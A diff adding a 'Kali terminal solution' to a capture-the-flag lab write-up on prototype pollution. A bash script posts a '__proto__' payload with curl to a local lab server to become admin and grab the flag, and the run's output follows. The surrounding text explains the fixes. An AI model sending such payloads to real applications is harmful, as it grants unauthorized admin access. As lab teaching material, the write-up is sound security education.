@@ -165,6 +165,40 @@ $ python3 solves/s31_proto.py
 
 **Why it works:** The merge treats `__proto__` as an ordinary key. Fixes: skip `__proto__`/`constructor`/`prototype` keys, create objects with `Object.create(null)`, use `Map`, or freeze the prototype (`Object.freeze(Object.prototype)`).
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s31 -->
+_File: `challenges/web/scripts/lab/solves/s31_proto.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 31 Prototype pollution from a Kali terminal: a direct isAdmin is filtered; {"__proto__":{"isAdmin":true}} is merged.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+N=http://localhost:5005
+curl -s -X POST $N/api/reset >/dev/null
+echo "[*] before: $(curl -s $N/api/admin)"
+curl -s -X POST $N/api/profile -d '{"isAdmin":true}'; echo "   <- direct property"
+curl -s -X POST $N/api/profile -d '{"__proto__":{"isAdmin":true}}'; echo "   <- polluted prototype"
+curl -s $N/api/admin | tee /tmp/wk/w31; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w31 | head -1)"
+```
+<!-- END demo-kali s31 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s31 -->
+```text
+$ bash solves/s31_proto.sh
+[*] before: {"error":"admins only"}
+{"error":"isAdmin cannot be set by users"}   <- direct property
+{"profile":{"name":"guest"}}   <- polluted prototype
+{"flag":"FLAG{proto_poisoned_every_object}"}
+[+] FLAG: FLAG{proto_poisoned_every_object}
+```
+<!-- END demo-kali-output s31 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
